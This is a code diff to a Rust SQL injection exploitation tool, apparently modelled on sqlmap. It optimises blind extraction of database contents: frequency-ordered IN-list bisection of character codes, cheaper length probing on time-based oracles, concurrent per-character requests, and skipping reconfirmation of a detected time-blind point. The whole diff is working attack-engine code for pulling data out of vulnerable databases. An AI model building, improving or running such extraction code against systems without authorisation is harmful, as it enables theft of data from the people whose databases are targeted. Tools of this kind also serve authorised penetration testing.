@@ -18,6 +18,7 @@
 use crate::detect::{place_in_scope, Baseline, DetectCtx};
 use crate::model::{InjectionPoint, Parameter};
 use anyhow::{anyhow, Result};
+use futures::future;
 use rsmap_http::{PageSignature, Response};
 use rsmap_payloads::{
     default_boundaries, dialect::Dialect, generic::union_exprs, Boundary, Dbms, Technique,
@@ -32,10 +33,38 @@ const MARK_POST: &str = "pMsRqQ";
 
 /// Largest string length the blind engine will read (bounds request count).
 const MAX_BLIND_LEN: usize = 4096;
-/// Upper bound of the character-code search (covers ASCII + Latin-1).
+
+/// Byte values 0..=255 ordered by expected descending frequency in typical
+/// extracted text — mostly SQL identifiers and dumped column values: lowercase
+/// letters by English-text frequency (identifiers/words are overwhelmingly
+/// lowercase), then digits/underscore/space/common punctuation (common in
+/// names like `user_id` and in data), then uppercase, then everything else.
+///
+/// [`Retriever::blind_char_code`] bisects this order with `IN (...)` tests
+/// instead of numeric `>` comparisons. On the time-blind oracle a *true*
+/// answer costs a whole `time_sec` delay and *false* is nearly free; framing
+/// each step as "is it in the *less* likely half" makes the common,
+/// expected-case answer the cheap one instead of a coin flip, while keeping
+/// the same worst case (≤8 steps for 256 candidates) as plain bisection.
 /// shortcut: Latin-1 only; multibyte/UTF-8 values read wrong. Upgrade when
 /// extracting non-Latin-1 data (widen the search and decode per-codepoint).
-const MAX_CHAR_CODE: u32 = 255;
+fn frequency_order() -> Vec<u8> {
+    const COMMON: &str = "etaoinshrdlcumwfgypbvkjxqz0123456789_ .,-:/@ETAOINSHRDLCUMWFGYPBVKJXQZ";
+    let mut seen = [false; 256];
+    let mut order = Vec::with_capacity(256);
+    for b in COMMON.bytes() {
+        if !seen[b as usize] {
+            seen[b as usize] = true;
+            order.push(b);
+        }
+    }
+    for b in 0u32..=255 {
+        if !seen[b as usize] {
+            order.push(b as u8);
+        }
+    }
+    order
+}
 
 /// How a confirmed point yields data.
 #[derive(Debug, Clone)]
@@ -159,9 +188,15 @@ impl<'a> Retriever<'a> {
         if len == 0 {
             return Ok(Some(String::new()));
         }
+        // Every position's search is independent of every other's, so run
+        // them concurrently: `--threads` already bounds how many requests the
+        // engine lets in flight at once (default 1, so this is a no-op
+        // there), but until now extraction never issued more than one
+        // request at a time to let that flag do anything.
+        let codes = future::join_all((1..=len).map(|pos| self.blind_char_code(expr, pos))).await;
         let mut out = String::with_capacity(len);
-        for pos in 1..=len {
-            let code = self.blind_char_code(expr, pos).await?;
+        for code in codes {
+            let code = code?;
             if code == 0 {
                 break; // treat a 0 byte as end-of-string
             }
@@ -171,43 +206,59 @@ impl<'a> Retriever<'a> {
     }
 
     /// Binary-search `LENGTH(expr)`.
+    ///
+    /// Asks `len<=bound` rather than `len>bound`: on the time-blind oracle a
+    /// *true* answer costs a whole `time_sec` delay and *false* is nearly
+    /// free, so for the common case (a short value) growing the bound with
+    /// `>` pays a delay on every doubling step while it's still exceeded;
+    /// asking `<=` instead means every doubling before the one that finally
+    /// contains the value is the cheap, free answer, and only the single
+    /// step that first contains it costs a delay. Harmless on boolean-blind,
+    /// where every `eval_cond` costs one request regardless of its answer.
     async fn blind_length(&self, expr: &str) -> Result<usize> {
         let len_expr = self.dialect.length(expr);
-        // Exponentially find an upper bound where `len > hi` is false.
+        let mut lo = 0usize;
         let mut hi = 1usize;
-        while self.eval_cond(&format!("{len_expr}>{hi}")).await? {
+        while !self.eval_cond(&format!("{len_expr}<={hi}")).await? {
+            lo = hi;
             hi = hi.saturating_mul(2);
             if hi >= MAX_BLIND_LEN {
                 hi = MAX_BLIND_LEN;
                 break;
             }
         }
-        // Smallest n with `len > n` false equals the length.
-        let (mut lo, mut hi) = (0usize, hi);
         while lo < hi {
-            let mid = (lo + hi) / 2;
-            if self.eval_cond(&format!("{len_expr}>{mid}")).await? {
-                lo = mid + 1;
-            } else {
+            let mid = lo + (hi - lo) / 2;
+            if self.eval_cond(&format!("{len_expr}<={mid}")).await? {
                 hi = mid;
+            } else {
+                lo = mid + 1;
             }
         }
         Ok(lo)
     }
 
-    /// Binary-search the character code at 1-based `pos`.
+    /// Find the character code at 1-based `pos` by repeatedly halving a
+    /// candidate set ordered by [`frequency_order`], via an `IN (...)`
+    /// membership test, rather than numeric bisection. See that function's
+    /// doc comment for why this is the same worst case but a much cheaper
+    /// expected case on the time-blind oracle.
     async fn blind_char_code(&self, expr: &str, pos: usize) -> Result<u32> {
         let ch_expr = self.dialect.char_code_at(expr, pos);
-        let (mut lo, mut hi) = (0u32, MAX_CHAR_CODE);
-        while lo < hi {
-            let mid = (lo + hi) / 2;
-            if self.eval_cond(&format!("{ch_expr}>{mid}")).await? {
-                lo = mid + 1;
-            } else {
-                hi = mid;
+        let mut cands = frequency_order();
+        while cands.len() > 1 {
+            let mid = cands.len() / 2;
+            let unlikely = cands.split_off(mid);
+            let list = unlikely
+                .iter()
+                .map(u8::to_string)
+                .collect::<Vec<_>>()
+                .join(",");
+            if self.eval_cond(&format!("{ch_expr} IN ({list})")).await? {
+                cands = unlikely;
             }
         }
-        Ok(lo)
+        Ok(cands[0] as u32)
     }
 
     /// Evaluate a boolean SQL condition through the live point.
@@ -300,7 +351,7 @@ pub async fn establish<'a>(
                 .find(|p| p.place == ip.place && p.name == ip.parameter),
             default_boundaries().iter().find(|b| b.label == ip.boundary),
         ) {
-            if let Some(r) = try_point(ctx, param, boundary, &baseline).await? {
+            if let Some(r) = try_point(ctx, param, boundary, &baseline, Some(ip)).await? {
                 return Ok(Some(r));
             }
         }
@@ -315,7 +366,7 @@ pub async fn establish<'a>(
         .filter(|p| place_in_scope(p.place, ctx.level))
     {
         for boundary in ctx.boundaries() {
-            if let Some(r) = try_point(ctx, param, boundary, &baseline).await? {
+            if let Some(r) = try_point(ctx, param, boundary, &baseline, None).await? {
                 return Ok(Some(r));
             }
         }
@@ -325,11 +376,16 @@ pub async fn establish<'a>(
 
 /// Try to establish a retriever at one (param, boundary), in read-speed order
 /// (UNION, boolean, error, time), limited to the techniques the context enables.
+/// `hint`, when it names this exact point already confirmed by detection, lets
+/// time-blind skip re-confirming the delay: detection just paid two full
+/// `time_sec` round trips to prove it reproducibly stalls here, so redoing
+/// that in `confirm_time` would silently double it for zero new information.
 async fn try_point<'a>(
     ctx: &'a DetectCtx,
     param: &Parameter,
     boundary: &'static Boundary,
     baseline: &Baseline,
+    hint: Option<&InjectionPoint>,
 ) -> Result<Option<Retriever<'a>>> {
     let wants = |t: Technique| ctx.techniques.contains(&t);
 
@@ -385,9 +441,20 @@ async fn try_point<'a>(
     }
 
     if wants(Technique::TimeBlind) {
-        if let Some((threshold_ms, stacked)) =
+        let already_confirmed = matches!(
+            hint,
+            Some(h) if h.technique == Technique::TimeBlind && h.dbms == Some(dbms)
+        );
+        let confirmed = if already_confirmed {
+            let secs = ctx.time_sec.max(1);
+            Some((
+                (secs as u128) * 1000 * 9 / 10,
+                dialect.stacked_cond_sleep("1=1", secs).is_some(),
+            ))
+        } else {
             confirm_time(ctx, param, boundary, baseline, &dialect).await?
-        {
+        };
+        if let Some((threshold_ms, stacked)) = confirmed {
             return Ok(Some(Retriever {
                 ctx,
                 param: param.clone(),
